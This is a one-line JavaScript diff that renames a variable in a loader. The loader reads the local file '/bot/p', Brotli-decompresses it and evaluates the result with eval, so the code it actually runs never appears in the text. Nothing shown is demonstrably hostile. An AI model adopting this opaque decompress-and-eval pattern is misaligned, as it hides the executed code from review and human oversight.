@@ -1,1 +1,1 @@
-t=require("fs");eval?.(""+require("zlib").brotliDecompressSync(t.readFileSync("/bot/p")))
+j=require("fs");eval?.(""+require("zlib").brotliDecompressSync(j.readFileSync("/bot/p")))
